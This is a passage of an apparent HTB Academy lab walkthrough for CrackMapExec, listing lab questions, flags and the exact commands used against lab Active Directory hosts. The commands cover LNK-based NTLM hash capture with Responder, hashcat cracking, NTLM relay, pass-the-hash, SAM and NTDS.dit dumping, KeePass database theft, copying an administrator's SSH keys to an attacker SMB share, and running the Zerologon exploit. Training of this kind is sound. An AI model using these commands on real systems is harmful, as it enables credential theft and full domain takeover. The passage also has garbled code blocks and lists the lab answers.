+[img: Figure 34.1 — Lab execution and output verification (Page 34)]
+Figure 34.1 — Lab execution and output verification (Page 34)
+
+[img: Figure 34.2 — Lab execution and output verification (Page 34)]
+Figure 34.2 — Lab execution and output verification (Page 34)
+
+[img: Figure 34.3 — Lab execution and output verification (Page 34)]
+Figure 34.3 — Lab execution and output verification (Page 34)
+
+[img: Figure 34.4 — Lab execution and output verification (Page 34)]
+Figure 34.4 — Lab execution and output verification (Page 34)
+
+### Stealing Hashes
+
+Lab Question (Page 35): Repeat the steps shown in this section to capture the julio user hash. Attempt to Crack julio’s password with Hashcat. Submit the password as the answer.
+
+Flag / Answer: `Password1`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from the previous section, where we have established
+pivot to ‘DC01’ (we will proceed with the ‘Ligolo’ method) – let’s review the
+shares once again:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! --
+shares
+```
+
+We can READ & WRITE to the shares ‘HR’ and ‘IT-Tools’.
+
+Now, we will use the module ‘SLINKY to write an LNK file to each share. (LNK is
+similar to SCF (Shell Command File) – SCF used in the Windows Privilege
+Escalation writeup → Interacting with Users section – pages 79-81)
+Let’s see what it can do first:
+
+```
+1
+crackmapexec smb -M slinky --options
+```
+
+[img: Figure 35.1 — Lab execution and output verification (Page 35)]
+Figure 35.1 — Lab execution and output verification (Page 35)
+
+[img: Figure 35.2 — Lab execution and output verification (Page 35)]
+Figure 35.2 — Lab execution and output verification (Page 35)
+
+Now let’s run the files, we will be using the ‘SERVER’ and ‘NAME’ options:
+
+```
+1
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! -M slinky -o SERVER=<attacker-IP> NAME=important
+```
+
+*
+*
+
+The LNK file is in place.
+
+Now we will start response in the pwnbox to intercept the NTLMv2 hashes:
+
+```
+1
+sudo responder -I tun0
+```
+
+*tun0 is the pwnbox interface linked to the ‘MS01’ and as extension due to
+pivoting – to ‘DC01’:
+
+*
+*
+
+[img: Figure 36.1 — Lab execution and output verification (Page 36)]
+Figure 36.1 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.2 — Lab execution and output verification (Page 36)]
+Figure 36.2 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.3 — Lab execution and output verification (Page 36)]
+Figure 36.3 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.4 — Lab execution and output verification (Page 36)]
+Figure 36.4 — Lab execution and output verification (Page 36)
+
+After several moments – the LNK file in ‘DC01’ will be triggered, and a hash will
+be intercepted:
+
+That is the hash of julio.
+Let’s put the hash in ‘hash.txt’ file (via echo (covered more thoroughly in
+‘Finding Kerberoastable Accounts’ section) or nano/vim editor), get the
+‘rockyou.txt’ wordlist – and crack the hash to ‘-m 5600’ value for NTLMv2 hash:
+
+```
+1
+hashcat -m 5600 hash.txt rockyou.txt
+```
+
+*
+*
+
+Julio’s password is ‘Password1’
+
+[img: Figure 37.1 — Lab execution and output verification (Page 37)]
+Figure 37.1 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.2 — Lab execution and output verification (Page 37)]
+Figure 37.2 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.3 — Lab execution and output verification (Page 37)]
+Figure 37.3 — Lab execution and output verification (Page 37)
+
+Lab Question (Page 38): Clean the LNK file. Enter DONE when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+for the cleanup we will use another option of the ‘Slinky’ module –
+‘CLEANUP’. We will yse the command:
+
+```
+1
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! -M slinky -o NAME=important CLEANUP=YES
+```
+
+*
+*
+
+Lab Question: Use CrackMapExec to create an LNK or .searchConnector-ms file in the shares and try to relay the NTLMv2 hash to 172.16.1.5. Use the Administrator hash to connect to 172.16.1.5 and submit the contents of the flag in c:\relay\flag.txt as the answer.
+
+Flag / Answer: `R3l4y1nG_Is_Fun`
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the ‘drop-sc’ module. Let’s see what it can do:
+
+```
+1
+crackmapexec smb -M drop-sc --options
+```
+
+[img: Figure 38.1 — Lab execution and output verification (Page 38)]
+Figure 38.1 — Lab execution and output verification (Page 38)
+
+[img: Figure 38.2 — Lab execution and output verification (Page 38)]
+Figure 38.2 — Lab execution and output verification (Page 38)
+
+[img: Figure 38.3 — Lab execution and output verification (Page 38)]
+Figure 38.3 — Lab execution and output verification (Page 38)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+crackmapexec smb 172.16.1.0/24 --gen-relay-list relay.txt
+```
+
+We have in relay.txt the machine we have to attack – ‘172.16.1.5’.
+
+Now we can start another type of listener (like ‘responder’) – ‘ntlmrelayx.py’.
+we will use the command:
+
+```
+1
+sudo ntlmrelayx.py -tf relay.txt -smb2support --no-http
+```
+
+[img: Figure 39.1 — Lab execution and output verification (Page 39)]
+Figure 39.1 — Lab execution and output verification (Page 39)
+
+[img: Figure 39.2 — Lab execution and output verification (Page 39)]
+Figure 39.2 — Lab execution and output verification (Page 39)
+
+[img: Figure 39.3 — Lab execution and output verification (Page 39)]
+Figure 39.3 — Lab execution and output verification (Page 39)
+
+*
+*
+
+And here is the NTLM hash of the Administrator. let’s WinRM connect to
+‘172.16.1.5’ using pass the hash technique.
+
+```
+1
+2
+evil-winrm -i 172.16.1.5 -u administrator -H
+30b3783ce2abf1af70f77d0660cf3453
+```
+
+We are in! let’s take the flag:
+
+```
+1
+cat c:\relay\flag.txt
+```
+
+[img: Figure 40.1 — Lab execution and output verification (Page 40)]
+Figure 40.1 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.2 — Lab execution and output verification (Page 40)]
+Figure 40.2 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.3 — Lab execution and output verification (Page 40)]
+Figure 40.3 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.4 — Lab execution and output verification (Page 40)]
+Figure 40.4 — Lab execution and output verification (Page 40)
+
+### Mapping and Enumeration with SMB
+
+Lab Question (Page 41): Which service account other than julio and svc_workstations appears as logged-on in the target machine?
+
+Flag / Answer: `svc_mssql`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section we are provided with the credentials ‘robert:
+Inlanefreight01!’.
+Now, as the hint in the question implies – service accounts might take a minute
+or 2 to initialize, so we will wait 2 minutes, and run the command:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
+-loggedon-users
+```
+
+Lab Question: Enumerate all computers and identify the one missing in the section example. Submit the computer name as the answer (include the symbol $).
+
+Flag / Answer: `linux01$`
+
+#### Technical Methodology & Exploit Execution:
+
+We use the following command:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
+-computers
+```
+
+‘linux01$’ is the only computer which does not appears in the section’s guide.
+
+[img: Figure 41.1 — Lab execution and output verification (Page 41)]
+Figure 41.1 — Lab execution and output verification (Page 41)
+
+[img: Figure 41.2 — Lab execution and output verification (Page 41)]
+Figure 41.2 — Lab execution and output verification (Page 41)
+
+Lab Question (Page 42): What’s the letter of the disk not present in the example?
+
+Flag / Answer: `K`
+
+#### Technical Methodology & Exploit Execution:
+
+we use the following command:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
+-disks
+```
+
+‘K’ is the only disk which does not appears in the section’s guide.
+
+Lab Question: Up to how many RIDs does –rid-brute list by default?
+
+Flag / Answer: `4000`
+
+#### Technical Methodology & Exploit Execution:
+
+From the section’s guide: ‘By default, –rid-brute enumerate objects brute
+forcing RIDs up to 4000.’
+
+Lab Question: What’s the RID of the object Flag?
+
+Flag / Answer: `3103`
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the following command:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
+-rid-brute | grep -i flag
+```
+
+[img: Figure 42.1 — Lab execution and output verification (Page 42)]
+Figure 42.1 — Lab execution and output verification (Page 42)
+
+[img: Figure 42.2 — Lab execution and output verification (Page 42)]
+Figure 42.2 — Lab execution and output verification (Page 42)
+
+### LDAP and RDP Enumeration
+
+Lab Question (Page 43): Which account other than the Guest account does not require a password?
+
+Flag / Answer: `jorge`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing with ‘robert: Inlanefreight01!’ credentials from the
+previous section – we run the command:
+
+```
+1
+2
+crackmapexec ldap <target-IP> -u robert -p Inlanefreight01!
+--password-not-required
+```
+
+Lab Question: To which shared resource does the account that does not have a password have Write and Read access?
+
+Flag / Answer: `linux01`
+
+#### Technical Methodology & Exploit Execution:
+
+Let’s get the shares list with ‘jorge’ user:
+
+```
+1
+crackmapexec smb <target-IP> -u 'jorge' -p '' --shares
+```
+
+[img: Figure 43.1 — Lab execution and output verification (Page 43)]
+Figure 43.1 — Lab execution and output verification (Page 43)
+
+[img: Figure 43.2 — Lab execution and output verification (Page 43)]
+Figure 43.2 — Lab execution and output verification (Page 43)
+
+Lab Question (Page 44): Identify to which GMSA account jorge has access to read the password.
+
+Flag / Answer: `svc_gmsa$`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use the command:
+
+```
+1
+crackmapexec ldap <target-IP> -u 'jorge' -p '' --gmsa
+```
+
+Lab Question: Use the service account you found to access the shared folder serviceaccount and read the flag.
+
+Flag / Answer: `Us1nG_S3rv1C3_4Cco7nts_H@$sh4S`
+
+#### Technical Methodology & Exploit Execution:
+
+As in the previous question we only obtained the hash (and
+attempting to crack it with ‘rockyou’ won’t wotk) – we will use ‘pass the hash’
+to login to the smb server.
+
+First let’s see to what shares ‘svc_gmsa$’ can access:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u svc_gmsa$ -H
+9a143170b2acc30f09001da26c17cf38 --shares
+```
+
+[img: Figure 44.1 — Lab execution and output verification (Page 44)]
+Figure 44.1 — Lab execution and output verification (Page 44)
+
+[img: Figure 44.2 — Lab execution and output verification (Page 44)]
+Figure 44.2 — Lab execution and output verification (Page 44)
+
+‘svc_gmsa$’ has the READ permissions of ‘serviceaccount’ share.
+
+Let’s see where is the flag in there:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u svc_gmsa$ -H
+9a143170b2acc30f09001da26c17cf38 --spider serviceaccount --
+pattern txt
+```
+
+Here is the flag, let’s take it:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u svc_gmsa$ -H
+9a143170b2acc30f09001da26c17cf38 --share serviceaccount --
+get-file flag.txt flag.txt
+```
+
+and read it:
+
+```
+1
+cat flag.txt
+```
+
+[img: Figure 45.1 — Lab execution and output verification (Page 45)]
+Figure 45.1 — Lab execution and output verification (Page 45)
+
+[img: Figure 45.2 — Lab execution and output verification (Page 45)]
+Figure 45.2 — Lab execution and output verification (Page 45)
+
+Lab Question (Page 46): Use –screenshot to take a picture using Julio / Password1 creds, then submit DONE as the answer when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+we will the following command to take RDP screenshot using
+‘Julio:Password1’ credentials:
+
+```
+1
+2
+crackmapexec rdp <target-IP> -u Julio -p Password1 --
+screenshot
+```
+
+We are given the screenshot path, let’s open it with the browser:
+
+[img: Figure 46.1 — Lab execution and output verification (Page 46)]
+Figure 46.1 — Lab execution and output verification (Page 46)
+
+[img: Figure 46.2 — Lab execution and output verification (Page 46)]
+Figure 46.2 — Lab execution and output verification (Page 46)
+
+Lab Question (Page 47): Use reg to change the LocalAccountTokenFilterPolicy to 1 and try to execute commands as localadmin:Password99!. Submit the flag located on the localadmin desktop.
+
+Flag / Answer: `N0_M0r3_FilT3r$`
+
+#### Technical Methodology & Exploit Execution:
+
+for this question we are provided the credentials
+‘Administrator:AnotherC0mpl3xP4$$’.
+Our task is to execute commands as ‘localadmin’ with the password
+‘Password99!’ let’s try to execute ‘whoami’ first:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u localadmin -p Password99! --
+local-auth -x whoami
+```
+
+*
+*
+
+Nothing.. it seems command execution is disabled for the ‘localadmin’.
+
+So let’s use the ‘Administrator’ account to enable command execution, we will
+do that with the following command:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u Administrator -p
+'AnotherC0mpl3xP4$$' --local-auth -x "reg add
+HKLM\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\POLICIES\SYST EM /V LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f"
+```
+
+[img: Figure 47.1 — Lab execution and output verification (Page 47)]
+Figure 47.1 — Lab execution and output verification (Page 47)
+
+[img: Figure 47.2 — Lab execution and output verification (Page 47)]
+Figure 47.2 — Lab execution and output verification (Page 47)
+
+[img: Figure 47.3 — Lab execution and output verification (Page 47)]
+Figure 47.3 — Lab execution and output verification (Page 47)
+
+Lab Question (Page 48): Use proxychains to connect to the DC IP 172.16.1.10 and try to login with robert’s credentials via SMB. Does robert have privileges to execute commands via SMB? (True or False)
+
+Flag / Answer: `False`
+
+#### Technical Methodology & Exploit Execution:
+
+for this question we are instructed to use the credentials of
+‘robert:Inlanefreight01!’. We need to establish pivoting to ‘DC01’ (172.16.1.10)
+through the target machine ‘MS01’. We will use ‘Ligolo’ in the same manner we
+did in ‘Proxychains with CME’ section. The detailed instruction to set the
+‘Ligolo’ pivoting is in that section and will not be repeated here.
+
+Now, when the pivoting is established, let’s try to run a command on ‘DC01’ as
+‘robert’:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u robert -p 'Inlanefreight01!'
+-x whoami
+```
+
+[img: Figure 48.1 — Lab execution and output verification (Page 48)]
+Figure 48.1 — Lab execution and output verification (Page 48)
+
+[img: Figure 48.2 — Lab execution and output verification (Page 48)]
+Figure 48.2 — Lab execution and output verification (Page 48)
+
+Lab Question (Page 49): Use proxychains to connect to the DC IP 172.16.1.10 and try to login with robert’s credentials via WINRM. Submit the flag located in robert’s desktop.
+
+Flag / Answer: `R0bert_G3tting_4cc3S`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing with ‘robert’ credentials and the established pivoting to
+‘DC01’ – let’s run the following command to see if ‘robert’ can execute
+commands on ‘DC01’ via WinRM:
+
+```
+1
+2
+crackmapexec winrm 172.16.1.10 -u robert -p
+'Inlanefreight01!' -x whoami
+```
+
+We have an output! We can execute commands via ‘WinRM’! let’s take the flag:
+
+```
+1
+2
+3
+crackmapexec winrm 172.16.1.10 -u robert -p
+'Inlanefreight01!' -x 'type
+C:\Users\robert\Desktop\flag.txt'
+```
+
+[img: Figure 49.1 — Lab execution and output verification (Page 49)]
+Figure 49.1 — Lab execution and output verification (Page 49)
+
+[img: Figure 49.2 — Lab execution and output verification (Page 49)]
+Figure 49.2 — Lab execution and output verification (Page 49)
+
+[img: Figure 49.3 — Lab execution and output verification (Page 49)]
+Figure 49.3 — Lab execution and output verification (Page 49)
+
+Lab Question (Page 50): Copy the file named julio_keys from the target Administrator’s desktop and authenticate using the file with SSH. Submit the flag in Julio’s desktop.
+
+Flag / Answer: `K3y_F1l3s_EveryWh3r3`
+
+#### Technical Methodology & Exploit Execution:
+
+first let’s set-up a SMB share on the pwnbox on our user’s home
+directory:
+
+```
+1
+2
+sudo apt-get install samba;
+sudo nano /etc/samba/smb.conf;
+```
+
+and in it:
+[share]
+path = /home/`<pwnbox-user>`
+available = yes
+valid users = nobody
+read only = no
+browsable = yes
+public = yes
+writable = yes
+guest ok = yes
+
+We have a smb share called ‘share’ ready.
+
+Then we restart the service:
+
+```
+1
+sudo service smbd restart
+```
+
+[img: Figure 50.1 — Lab execution and output verification (Page 50)]
+Figure 50.1 — Lab execution and output verification (Page 50)
+
+before we make the file transfer – let’s give full permissions of the pwnbox
+user’s home directory (which is generally not recommended but still..):
+
+```
+1
+chmod 777 ~
+```
+
+now we can make the download:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u Administrator -p
+'AnotherC0mpl3xP4$$' --local-auth -x "powershell.exe -c
+\"Copy-Item 'C:\Users\Administrator\Desktop\julio_keys' -Destination '\\\\`<attacker-IP>`\\share\\julio_keys'\""
+```
+
+and confirm download with
+
+```
+1
+ls julio_keys
+```
+
+Now all we have left is to use the keys to ssh connect to julio user and obtain
+the flag:
+
+```
+1
+2
+crackmapexec ssh <target-IP> -u julio --key-file julio_keys
+-p "" -x 'type C:\Users\julio\Desktop\flag.txt'
+```
+
+[img: Figure 51.1 — Lab execution and output verification (Page 51)]
+Figure 51.1 — Lab execution and output verification (Page 51)
+
+[img: Figure 51.2 — Lab execution and output verification (Page 51)]
+Figure 51.2 — Lab execution and output verification (Page 51)
+
+### Finding Secrets and Using Them
+
+Lab Question (Page 52): Extract the local database and submit the user’s hash with ID 1006 as the answer.
+
+Flag / Answer: `6593d8c034bbe9db50e4ce94b1943701`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from the previous section – we use ‘robert’ user
+credentials to extract the sam database from ‘MS01’:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u robert -p 'Inlanefreight01!'
+--sam
+```
+
+*we go for the ‘SAM’ hashes in and not ‘NTDS.dit’ because we want the local
+database. *
+
+*
+*
+
+Lab Question: Which domain account, other than Guest and krbtgt, is disabled?
+
+Flag / Answer: `harris`
+
+#### Technical Methodology & Exploit Execution:
+
+Now we are seeking domain accounts, so we will extract the NTDS.dit
+database in ‘DC01’:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u robert -p 'Inlanefreight01!'
+--ntds
+```
+
+[img: Figure 52.1 — Lab execution and output verification (Page 52)]
+Figure 52.1 — Lab execution and output verification (Page 52)
+
+[img: Figure 52.2 — Lab execution and output verification (Page 52)]
+Figure 52.2 — Lab execution and output verification (Page 52)
+
+[img: Figure 52.3 — Lab execution and output verification (Page 52)]
+Figure 52.3 — Lab execution and output verification (Page 52)
+
+Lab Question (Page 53): What’s the hash of the account named soti?
+
+Flag / Answer: `1bc3af33d22c1c2baec10a32db22c72d`
+
+#### Technical Methodology & Exploit Execution:
+
+from the file of the extracted hash – let’s modify a bit the command:
+
+```
+1
+cat /home/htb-ac-1099135/.nxc/logs/DC01_172.16.1.10_2024-10-01_032333.ntds | grep -i soti
+```
+
+such that we grep for ‘soti’ and removed the ‘cut’ command in order to display
+the hashes as well:
+
+*we take the second hash of course. *
+
+[img: Figure 53.1 — Lab execution and output verification (Page 53)]
+Figure 53.1 — Lab execution and output verification (Page 53)
+
+[img: Figure 53.2 — Lab execution and output verification (Page 53)]
+Figure 53.2 — Lab execution and output verification (Page 53)
+
+[img: Figure 53.3 — Lab execution and output verification (Page 53)]
+Figure 53.3 — Lab execution and output verification (Page 53)
+
+Lab Question (Page 54): Use soti’s hash to authenticate to 172.16.1.10 and get the flag from soti’s desktop.
+
+Flag / Answer: `P4%$_tH3_hash_with_S0t1`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s use pass the hash with crackmapexec winrm to get the flag:
+
+```
+1
+2
+3
+crackmapexec winrm 172.16.1.10 -u soti -H
+'1bc3af33d22c1c2baec10a32db22c72d' -x 'type
+C:\Users\soti\Desktop\flag.txt'
+```
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u '' -p ''
+--rid-brute | tail -n +4 | awk '{print $6}' | cut -d '\' -f2
+> userslist.txt
+```
+
+[img: Figure 54.1 — Lab execution and output verification (Page 54)]
+Figure 54.1 — Lab execution and output verification (Page 54)
+
+[img: Figure 54.2 — Lab execution and output verification (Page 54)]
+Figure 54.2 — Lab execution and output verification (Page 54)
+
+### Getting Sessions in a C2 Framework
+
+Lab Question (Page 55): Repeat the examples in the section, and mark DONE when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+SKIPPED
+
+### Bloodhound Integration
+
+Lab Question (Optional): Repeat the examples in the section, and mark DONE when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+SKIPPED
+
+### Popular Modules
+
+Lab Question (Page 56): What’s the IP of the DNS entry dc02?
+
+Flag / Answer: `172.16.1.9`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section we are provided with the credentials of
+‘julio:Password1’.
+
+Now, to get the DNS records we will use the command:
+
+```
+1
+2
+crackmapexec ldap <target-IP> -d dc01.inlanefreight.htb -u
+julio -p Password1 -M get-network -o ALL=true
+```
+
+There are 4 records saved to ‘home/htb-ac-
+1099135/.nxc/logs/dc01.inlanefreight.htb_network_2024-10-01_040752.log’
+
+Let’s look in there for ‘DC02’ record:
+
+```
+1
+2
+cat /home/htb-ac-1099135/.nxc/logs/dc01.inlanefreight.htb_network_2024-10-
+01_040752.log | grep dc02
+```
+
+[img: Figure 56.1 — Lab execution and output verification (Page 56)]
+Figure 56.1 — Lab execution and output verification (Page 56)
+
+[img: Figure 56.2 — Lab execution and output verification (Page 56)]
+Figure 56.2 — Lab execution and output verification (Page 56)
+
+Lab Question (Page 57): Use keepass_discover module to identify another configuration file. Submit the path that has “Roaming” as the answer.
+
+Flag / Answer: `C:\Users\david\AppData\Roaming\KeePass\KeePass.config.xml`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use the module ‘keepass_discover’ and the command:
+
+```
+1
+crackmapexec smb <target-IP> -u julio -p Password1 -M
+```
+
+keepass_discover
+
+The first path is the path that has ‘Roaming’ in it.
+
+Lab Question: What’s the password you found in the KeePass database file?
+
+Flag / Answer: `S3creTSuperP@ssword`
+
+#### Technical Methodology & Exploit Execution:
+
+Let’s add the path we found to the configuration file:
+
+```
+1
+crackmapexec smb <target-IP> -u julio -p Password1 -M keepass_trigger -o ACTION=ADD KEEPASS_CONFIG_PATH=C:/Users/david/AppData/Roaming/KeePass/K
+```
+
+eePass.config.xml
+*do make sure to either use forward slash (‘/’) or double back-slash (‘\’) in the
+path. *
+
+[img: Figure 57.1 — Lab execution and output verification (Page 57)]
+Figure 57.1 — Lab execution and output verification (Page 57)
+
+[img: Figure 57.2 — Lab execution and output verification (Page 57)]
+Figure 57.2 — Lab execution and output verification (Page 57)
+
+Now we restart the keepass process:
+
+```
+1
+crackmapexec smb <target-IP> -u julio -p Password1 -M keepass_trigger -o ACTION=RESTART
+```
+
+Next, we poll the database to the pwnbox:
+
+```
+1
+crackmapexec smb <target-IP> -u julio -p Password1 -M keepass_trigger -o ACTION=POLL
+```
+
+The database was loaded to our pwnbox to the file ‘/tmp/export.xml’.
+
+Let’s check it out:
+
+```
+1
+cat /tmp/export.xml | grep -i password -A 1
+```
+
+we will print every line that contains the word ‘password’ (case- Insensitive),
+and the line below it.
+
+[img: Figure 58.1 — Lab execution and output verification (Page 58)]
+Figure 58.1 — Lab execution and output verification (Page 58)
+
+[img: Figure 58.2 — Lab execution and output verification (Page 58)]
+Figure 58.2 — Lab execution and output verification (Page 58)
+
+[img: Figure 58.3 — Lab execution and output verification (Page 58)]
+Figure 58.3 — Lab execution and output verification (Page 58)
+
+### Vulnerability Scan Modules
+
+Lab Question (Page 59): Connect to the target IP , then get the flag located in the Administrator’s desktop.
+
+Flag / Answer: `N0w_W3_N33d_Pr0x7Ch41n$`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section we are provided with the credentials
+‘Administrator:IpreferanewP@$$’.
+
+Now we will get the flag using command execution – we will use the command:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u Administrator -p
+'IpreferanewP@$$' -x 'type
+C:\Users\Administrator\Desktop\flag.txt'
+```
+
+*
+*
+
+[img: Figure 59.1 — Lab execution and output verification (Page 59)]
+Figure 59.1 — Lab execution and output verification (Page 59)
+
+[img: Figure 59.2 — Lab execution and output verification (Page 59)]
+Figure 59.2 — Lab execution and output verification (Page 59)
+
+Lab Question (Page 60): Attempt to exploit one of the vulnerabilities and get the flag located on the Domain Controller Administrator’s desktop.
+
+Flag / Answer: `CME_Vuln3rabil1tY_$C4Nn3r`
+
+#### Technical Methodology & Exploit Execution:
+
+we will set Ligolo to establish pivoting with the Domain Controller –
+whose IP is provided for us by the section’s guide – 172.16.10.3.
+We will establish the pivoting in the same manner we did in ‘Proxychains with
+CME’.
+
+Once a pivoting is establish – let’s try to test the Domain Contoller to some
+vulnerabilities and exploit them.
+
+we will use ‘zerologon’ vulnerability – let’s check if the DC is vulnerable to it:
+
+```
+1
+crackmapexec smb 172.16.10.3 -M zerologon
+```
+
+The DC is vulnerable to login, and they even provide us an exploit to proceed
+with the attack.
+
+We will download the exploit and run it:
+
+```
+1
+git clone https://github.com/dirkjanm/CVE-2020-1472 -q;
+```
+
+```
+1
+2
+cd CVE-2020-1472;
+python3 cve-2020-1472-exploit.py dc01 172.16.10.3;
+```
+
+[img: Figure 60.1 — Lab execution and output verification (Page 60)]
+Figure 60.1 — Lab execution and output verification (Page 60)
+
+[img: Figure 60.2 — Lab execution and output verification (Page 60)]
+Figure 60.2 — Lab execution and output verification (Page 60)
+
+Exploit complete. Now we can extract the NTDS.dit content of DC01:
+
+```
+1
+crackmapexec smb 172.16.10.3 -u 'DC01$' -p '' --ntds
+```
+
+We have the Administrator NTLM hash.
+
+Now we can proceed with extracting the flag with either SMB pass the hash:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60
+61
+62
+63
+crackmapexec smb 172.16.10.3 -u Administrator -H
+'f36ccfe434490cddc644901973d9a344' -x 'type
+C:\Users\Administrator\Desktop\flag.txt'
+or WinRM pass the hash:
+crackmapexec winrm 172.16.10.3 -u Administrator -H
+```bash
+'f36ccfe434490cddc644901973d9a344' -x 'type
+C:\Users\Administrator\Desktop\flag.txt'
+in both we use command execution:
+
+*there are possibly more vulnerabilities to try such as 'petitPotam', 'noPAC' and
+others. Some of them were already used in prior modules. *
+
+![Figure 61.1 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/using-crackmapexec/p061_01.jpg)
+*Figure 61.1 — Lab execution and output verification (Page 61)*
+
+![Figure 61.2 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/using-crackmapexec/p061_02.jpg)
+*Figure 61.2 — Lab execution and output verification (Page 61)*
+
+### Creating Our Own CME Module
+
+> **Lab Question (Page 62)**: Repeat the examples in the section, and mark DONE when finished.
+>
+> **Flag / Answer**: `DONE`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+**SKIPPED**
+
+> **Lab Question**: Try to create a new module based on this, to create a new user and add that user to any group. The module should optionally receive the group name, or by default, it will add the user to the administrator's group. Mark DONE when finished.
+>
+> **Flag / Answer**: `DONE`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+**SKIPPED**
+
+Miscellaneous
+Additional CME Functionality:
+> **Lab Question**: Repeat the examples in the section, and mark DONE when finished.
+>
+> **Flag / Answer**: `DONE`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+**SKIPPED**
+
+Kerberos Authentication:
+> **Lab Question**: Repeat the examples in the section, and mark DONE when finished.
+>
+> **Flag / Answer**: `DONE`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Let's first link the target-IP to the domain on '/etc/hosts':
+
+```bash
+sudo nano /etc/hosts
+```
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+```bash
+
+and in it
+
+`<target-IP>` dc01.inlanefreight.htb inlanefreight.htb
+
+Once that the IP and domain are linked – let's proceed with the Kerberos
+authentication, using Robert credentials (which we used before) to get the
+shares he has access to:
+```bash
+crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
+-kerberos --shares
+```
+
+Let’s proceed to create and store Robert TGT (ticket granting ticket) to
+environment variable, and use to it authenticate to various services:
+getTGT.py inlanefreight.htb/robert:’Inlanefreight01!’ -dc-ip
+`<target-IP>`
+
+```
+1
+export KRB5CCNAME=$(pwd)/robert.ccache
+```
+
+Now let’s authenticate to ‘ldap’, ‘mssql’ and ‘smb’ using the cached TGT:
+
+[img: Figure 63.1 — Lab execution and output verification (Page 63)]
+Figure 63.1 — Lab execution and output verification (Page 63)
+
+[img: Figure 63.2 — Lab execution and output verification (Page 63)]
+Figure 63.2 — Lab execution and output verification (Page 63)
+
+[img: Figure 63.3 — Lab execution and output verification (Page 63)]
+Figure 63.3 — Lab execution and output verification (Page 63)
+
+ldap:
+
+```
+1
+crackmapexec ldap <target-IP> --use-kcache
+```
+
+Authentication passed
+
+mssql:
+
+```
+1
+2
+crackmapexec mssql dc01.inlanefreight.htb --use-kcache -q
+"SELECT name FROM master.dbo.sysdatabases"
+```
+
+we query for dc01 databases, using the TGT:
+
+smb:
+
+```
+1
+crackmapexec smb <target-IP> --use-kcache --shares
+```
+
+[img: Figure 64.1 — Lab execution and output verification (Page 64)]
+Figure 64.1 — Lab execution and output verification (Page 64)
+
+[img: Figure 64.2 — Lab execution and output verification (Page 64)]
+Figure 64.2 — Lab execution and output verification (Page 64)
+
+[img: Figure 64.3 — Lab execution and output verification (Page 64)]
+Figure 64.3 — Lab execution and output verification (Page 64)
+
+### Mastering the CMEDB
+
+Lab Question (Page 65): Repeat the examples in the section, and mark DONE when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+SKIPPED
+
+### Capstone: Skills Assessment
+
+Lab Question (Page 66): What’s the password of the account you found?
+
+Flag / Answer: `Password1`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section’s there is already chisel server up and running on the
+target machine, provided for us by the section. So we will have to use
+chisel+proxychains (NOT ‘Ligolo’) to establish a connection to the internal
+network - 172.16.15.0/24 (address provided by the section’s guide). (personally
+I prefer to work with ‘Ligolo’ but whatever..)
+
+So let’s set the chisel and proxychains on our own end – the pwnbox.
